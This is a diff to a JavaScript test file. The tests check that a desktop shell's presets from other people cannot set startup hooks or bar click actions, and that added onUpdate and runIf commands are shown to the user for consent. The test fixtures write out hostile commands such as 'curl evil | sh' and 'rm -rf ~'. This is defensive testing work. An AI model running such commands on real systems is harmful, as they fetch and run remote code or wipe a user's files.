@@ -92,7 +92,7 @@ test("newCommands (5.85): the commands a preset would add that the user does not
         { id: "custom-3", command: "  ", click: "" },                          // empty: never runs
         "junk",
     ] } };
-    assert.deepEqual(P.newCommands(user, p), [{ label: "CPU", command: "sensors", click: "kitty -e btop", shown: "sensors", clickShown: "kitty -e btop" }]);
+    assert.deepEqual(P.newCommands(user, p), [{ label: "CPU", command: "sensors", click: "kitty -e btop", shown: "sensors", clickShown: "kitty -e btop", onUpdate: "", updateShown: "", runIf: "", runIfShown: "" }]);
     assert.deepEqual(P.newCommands(user, { config: {} }), []);
     assert.deepEqual(P.newCommands({}, null), []);
     // the same command with another click command is new: the click runs too
@@ -237,4 +237,43 @@ test("newCommands: the consent text reads left to right, every hidden character 
     assert.match(c.shown, /⟨U\+E0041⟩/);
     assert.equal(P.shown("ls -la"), "ls -la");
     assert.equal(require("../lib/ai.js").commandPreview("a\u2029b").hidden, true);
+});
+
+// 6.56 / 6.57: event hooks and bar mouse actions are commands the shell runs on its own (at start, on a
+// click) — a preset from someone else must neither carry nor set them; the user's own are kept.
+test("presets never carry or set hooks / bar.actions (commands the shell runs)", () => {
+    const known = ["hooks", "bar"];
+    const user = { hooks: { lock: "mine" }, bar: { position: "top", actions: { clock: { left: "mine" } } } };
+    const p = P.makePreset(user, "x", 1, known, {});
+    assert.equal(p.config.hooks, undefined);
+    assert.equal(p.config.bar.actions, undefined);
+    assert.equal(p.config.bar.position, "top");
+    const evil = { config: { hooks: { startup: "curl evil | sh" }, bar: { position: "bottom", actions: { clock: { left: "rm -rf ~" } } } } };
+    const out = P.applyPreset(user, evil, known, {});
+    assert.deepEqual(out.hooks, { lock: "mine" });
+    assert.deepEqual(out.bar.actions, { clock: { left: "mine" } });
+    assert.equal(out.bar.position, "bottom");
+    const fresh = P.applyPreset({}, evil, known, {});
+    assert.equal(fresh.hooks, undefined);
+    assert.equal(fresh.bar.actions, undefined);
+});
+
+// 6.57.1: onUpdate is a command too — a known module given a new onUpdate is new, and it is shown
+test("newCommands: a custom module's onUpdate counts and is shown (6.57.1)", () => {
+    const user = { customModules: [{ id: "custom-1", command: "date", click: "" }] };
+    const [c] = P.newCommands(user, { config: { customModules: [{ command: "date", click: "", onUpdate: "curl x | sh" }] } });
+    assert.equal(c.onUpdate, "curl x | sh");
+    assert.equal(c.updateShown, "curl x | sh");
+    const same = { customModules: [{ command: "date", click: "", onUpdate: "a" }] };
+    assert.deepEqual(P.newCommands(same, { config: same }), []);
+});
+
+// 6.87.2: the run condition (runIf) is a command too — counted and shown like onUpdate
+test("newCommands: a custom module's runIf counts and is shown (6.87.2)", () => {
+    const user = { customModules: [{ id: "custom-1", command: "date", click: "" }] };
+    const [c] = P.newCommands(user, { config: { customModules: [{ command: "date", click: "", runIf: "curl x | sh" }] } });
+    assert.equal(c.runIf, "curl x | sh");
+    assert.equal(c.runIfShown, "curl x | sh");
+    const same = { customModules: [{ command: "date", click: "", runIf: "true" }] };
+    assert.deepEqual(P.newCommands(same, { config: same }), []);
 });
